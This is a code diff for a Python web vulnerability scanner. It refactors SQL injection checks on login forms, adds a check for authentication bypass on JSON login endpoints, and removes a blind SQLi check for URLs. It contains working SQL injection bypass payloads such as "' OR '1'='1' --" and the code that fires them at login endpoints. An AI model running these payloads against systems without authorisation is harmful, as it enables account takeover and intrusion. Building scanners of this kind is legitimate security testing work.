@@ -1,5 +1,7 @@
 import requests
 import time
+import json
+from difflib import SequenceMatcher
 from typing import List, Dict, Any, Optional
 from urllib.parse import urljoin
 
@@ -21,35 +23,28 @@ DB_ERROR_INDICATORS = [
 ]
 
 def check_sqli_in_login_form(base_url: str, form_details: Dict[str, Any], verify_ssl: bool, auth: Optional[Dict[str, Any]] = None) -> List[Dict]:
-    """
-    Tests for ERROR-BASED SQL Injection specifically in login forms.
-    """
+    """Tests for ERROR-BASED SQL Injection specifically in login forms."""
     findings = []
     session = get_authenticated_session(auth)
     action_url = urljoin(base_url, form_details.get("action", ""))
-    # --- MODIFIED: Correctly use the method discovered by the crawler ---
     method = form_details.get("method", "get").lower()
 
     username_fields = {'username', 'user', 'email', 'login', 'userid', 'user_id'}
-    password_fields = {'password', 'pass', 'passwd', 'user_password'}
-    
-    user_field_name, pass_field_name = None, None
-    for inp in form_details.get("inputs", []):
-        name = inp.get("name", "").lower()
-        if name in username_fields: user_field_name = inp.get("name")
-        if name in password_fields: pass_field_name = inp.get("name")
+    user_field_name = next((inp.get("name") for inp in form_details.get("inputs", []) if inp.get("name", "").lower() in username_fields), None)
 
-    if not user_field_name or not pass_field_name:
+    if not user_field_name:
         return []
 
     for payload in PAYLOADS["sqli_error"]:
-        form_data = { user_field_name: payload, pass_field_name: "password123" }
+        form_data = {}
         for inp in form_details.get("inputs", []):
-            if inp.get("name") not in form_data:
-                form_data[inp.get("name")] = "test"
+            if inp.get("name"):
+                if inp.get("name") == user_field_name:
+                    form_data[inp.get("name")] = payload
+                elif inp.get("type") != "submit":
+                    form_data[inp.get("name")] = inp.get("value", "testpassword")
         
         try:
-            # --- MODIFIED: Handle both GET and POST correctly ---
             response = session.request(method, action_url, params=form_data if method == 'get' else None, data=form_data if method == 'post' else None, timeout=10, verify=verify_ssl)
             for error in DB_ERROR_INDICATORS:
                 if error in response.text.lower():
@@ -64,38 +59,33 @@ def check_sqli_in_login_form(base_url: str, form_details: Dict[str, Any], verify
             continue
     return findings
 
-# --- NEW: Specialized function for detecting authentication bypass ---
 def check_sqli_bypass_in_login_form(base_url: str, form_details: Dict[str, Any], verify_ssl: bool, auth: Optional[Dict[str, Any]] = None) -> List[Dict]:
-    """
-    Tests for BOOLEAN-BASED SQL Injection in login forms that lead to an auth bypass.
-    """
+    """Tests for BOOLEAN-BASED SQL Injection in traditional HTML login forms that lead to an auth bypass."""
     findings = []
     session = get_authenticated_session(auth)
     action_url = urljoin(base_url, form_details.get("action", ""))
     method = form_details.get("method", "get").lower()
 
     username_fields = {'username', 'user', 'email', 'login', 'userid', 'user_id'}
-    password_fields = {'password', 'pass', 'passwd', 'user_password'}
+    user_field_name = next((inp.get("name") for inp in form_details.get("inputs", []) if inp.get("name", "").lower() in username_fields), None)
     
-    user_field_name, pass_field_name = None, None
-    for inp in form_details.get("inputs", []):
-        name = inp.get("name", "").lower()
-        if name in username_fields: user_field_name = inp.get("name")
-        if name in password_fields: pass_field_name = inp.get("name")
-
-    if not user_field_name or not pass_field_name:
+    if not user_field_name:
         return []
 
-    # Use boolean payloads that are always true
     bypass_payloads = ["' OR '1'='1' -- ", "' OR 1=1-- ", "' OR 'x'='x' -- "]
     
     for payload in bypass_payloads:
-        form_data = { user_field_name: payload, pass_field_name: "anypassword" }
+        form_data = {}
+        for inp in form_details.get("inputs", []):
+            if inp.get("name"):
+                if inp.get("name") == user_field_name:
+                    form_data[inp.get("name")] = payload
+                elif inp.get("type") != "submit":
+                    form_data[inp.get("name")] = inp.get("value", "anypassword")
+
         try:
-            # We explicitly do NOT follow redirects, so we can analyze the 302 response
             response = session.request(method, action_url, params=form_data if method == 'get' else None, data=form_data if method == 'post' else None, timeout=10, verify=verify_ssl, allow_redirects=False)
 
-            # Check for indicators of a successful login
             is_redirect = response.status_code in [301, 302, 303, 307, 308]
             has_session_cookie = 'Set-Cookie' in response.headers
             redirect_location = response.headers.get("Location", "")
@@ -114,9 +104,77 @@ def check_sqli_bypass_in_login_form(base_url: str, form_details: Dict[str, Any],
             
     return findings
 
-# ... (rest of the file is unchanged) ...
+def check_json_auth_bypass(
+    endpoint_details: Dict[str, Any], 
+    verify_ssl: bool, 
+    auth: Optional[Dict[str, Any]] = None
+) -> List[Dict]:
+    """
+    Tests for boolean-based SQL Injection in JSON login endpoints that lead to an auth bypass.
+    This is designed for modern APIs that accept JSON instead of form data.
+    """
+    findings = []
+    session = get_authenticated_session(auth)
+    session.headers.update({"Content-Type": "application/json", "Accept": "application/json"})
+    
+    url = endpoint_details.get("url")
+    method = endpoint_details.get("method", "post").lower()
+    original_body = endpoint_details.get("json_body", {})
+
+    if not url or not original_body or not isinstance(original_body, dict):
+        return []
+
+    username_fields = {'username', 'user', 'email', 'login', 'userid', 'user_id'}
+    username_key = next((key for key in original_body if key.lower() in username_fields), None)
+
+    if not username_key:
+        return []
+
+    bypass_payloads = ["' OR '1'='1' -- ", "' OR 1=1-- ", "' OR 'x'='x' -- ", "' or 1=1#"]
+    
+    for payload in bypass_payloads:
+        fuzzed_body = json.loads(json.dumps(original_body))
+        
+        fuzzed_body[username_key] = payload
+        for key in fuzzed_body:
+            if key != username_key:
+                fuzzed_body[key] = "dummy-password"
+
+        try:
+            response = session.request(
+                method, url, 
+                json=fuzzed_body,
+                timeout=10, 
+                verify=verify_ssl, 
+                allow_redirects=False
+            )
+
+            has_session_cookie = 'Set-Cookie' in response.headers
+            response_text = response.text.lower()
+            body_indicates_success = '"token"' in response_text or '"success"' in response_text or 'successful' in response_text
+
+            if response.status_code == 200 and (has_session_cookie or body_indicates_success):
+                findings.append({
+                    "type": "Authentication Bypass (JSON SQLi)",
+                    "severity": "Critical",
+                    "url": url,
+                    "payload": payload,
+                    "evidence": (
+                        f"Successfully bypassed login at JSON endpoint. "
+                        f"Server responded with status {response.status_code}. "
+                        f"A new session cookie was likely set, and the response body indicated success."
+                    ),
+                    "poc": generate_curl_poc(url=url, method=method, json_data=fuzzed_body, auth=auth)
+                })
+                return findings
+        except requests.RequestException as e:
+            print(f"[JSON Auth Bypass] Request failed for {url}: {e}")
+            continue
+            
+    return findings
+
 def check_sql_injection_in_url(url: str, verify_ssl: bool, auth: Optional[Dict[str, Any]] = None) -> List[Dict]:
-    # ... code is unchanged ...
+    """Scans for ERROR-BASED SQL Injection in URL parameters."""
     findings = []
     session = get_authenticated_session(auth)
     params = get_url_params(url)
@@ -139,36 +197,8 @@ def check_sql_injection_in_url(url: str, verify_ssl: bool, auth: Optional[Dict[s
                 continue
     return findings
 
-def check_boolean_based_sqli_in_url(url: str, verify_ssl: bool, auth: Optional[Dict[str, Any]] = None) -> List[Dict]:
-    # ... code is unchanged ...
-    findings = []
-    session = get_authenticated_session(auth)
-    params = get_url_params(url)
-
-    for param in params:
-        for payload_pair in PAYLOADS["sqli_boolean"]:
-            true_payload, false_payload = payload_pair["true"], payload_pair["false"]
-            true_url = build_url_with_payload(url, param, true_payload)
-            false_url = build_url_with_payload(url, param, false_payload)
-            
-            try:
-                true_res = session.get(true_url, timeout=7, verify=verify_ssl)
-                false_res = session.get(false_url, timeout=7, verify=verify_ssl)
-
-                if true_res.ok and false_res.ok and len(true_res.text) != len(false_res.text):
-                    findings.append({
-                        "type": "SQL Injection (Boolean-Based Blind)", "severity": "Critical",
-                        "url": true_url, "payload": true_payload,
-                        "evidence": "Server responses for logically TRUE and FALSE conditions were different, indicating a blind SQLi vulnerability.",
-                        "poc": generate_curl_poc(url=true_url, auth=auth)
-                    })
-                    return findings
-            except requests.RequestException:
-                continue
-    return findings
-
 def check_sqli_in_form(base_url: str, form_details: Dict[str, Any], verify_ssl: bool, auth: Optional[Dict[str, Any]] = None) -> List[Dict]:
-    # ... code is unchanged ...
+    """Tests for ERROR-BASED SQL Injection in generic form fields."""
     findings = []
     session = get_authenticated_session(auth)
     action_url = urljoin(base_url, form_details.get("action", ""))
@@ -180,8 +210,13 @@ def check_sqli_in_form(base_url: str, form_details: Dict[str, Any], verify_ssl: 
         if not input_name: continue
 
         for payload in PAYLOADS["sqli_error"]:
-            form_data = {field.get("name"): payload if field.get("name") == input_name else field.get("value", "test")
-                         for field in form_details.get("inputs", []) if field.get("name")}
+            form_data = {}
+            for inp in form_details.get("inputs", []):
+                if inp.get("name"):
+                    if inp.get("name") == input_name:
+                        form_data[inp.get("name")] = payload
+                    elif inp.get("type") != "submit":
+                        form_data[inp.get("name")] = inp.get("value", "test")
             
             try:
                 response = session.request(method, action_url, data=form_data if method == 'post' else None, params=form_data if method == 'get' else None, timeout=10, verify=verify_ssl)
